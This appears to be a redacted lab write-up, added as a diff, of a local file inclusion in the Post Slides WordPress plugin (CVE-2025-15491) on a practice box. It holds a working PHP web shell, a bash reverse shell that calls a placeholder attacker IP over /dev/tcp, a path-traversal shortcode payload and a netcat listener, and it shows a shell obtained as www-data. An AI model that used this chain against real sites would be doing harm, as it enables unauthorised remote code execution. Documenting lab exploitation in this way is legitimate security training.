@@ -1,0 +1,38 @@
+Wordplay (HackSmarter Labs) — Redacted Evidence: LFI and Reverse Shell
+======================================================================
+
+Vulnerability: Post Slides <= 1.0.1 Local File Inclusion (CVE-2025-15491)
+Source: lab console transcript, sanitized for public release.
+
+Attacker prep
+-------------
+$ echo '<?php system("/bin/bash /var/nfs/documents/bash.sh");?>' \
+    > /tmp/wordplay-nfs/shell.php
+$ cat > /tmp/wordplay-nfs/bash.sh << 'EOF'
+#!/bin/bash
+/bin/bash -i >& /dev/tcp/<ATTACKER_IP>/443 0>&1
+EOF
+$ chmod +x /tmp/wordplay-nfs/bash.sh
+$ ls -la /tmp/wordplay-nfs/shell.php /tmp/wordplay-nfs/bash.sh
+-rwxr-xr-x 1 shrdx shrdx 57 Dec 22 19:12 /tmp/wordplay-nfs/bash.sh
+-rw-rw-r-- 1 shrdx shrdx 56 Dec 22 19:12 /tmp/wordplay-nfs/shell.php
+
+Trigger (WordPress Page -> Shortcode block)
+-------------------------------------------
+[post-slides skin="../../../../var/nfs/documents/shell"]
+
+Shell catch
+-----------
+$ nc -nlvp 443
+listening on [any] 443 ...
+connect to [<ATTACKER_IP>] from (UNKNOWN) [10.0.18.156] 52144
+www-data@lklinux1:/var/www/html$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+www-data@lklinux1:/var/www/html$ hostname
+lklinux1
+
+Notes
+-----
+- Plugin appends `.php` to the skin value; traversal reaches NFS share.
+- Reverse-shell listener IP is redacted as <ATTACKER_IP>.
+- Uploaded shell files were removed during cleanup.
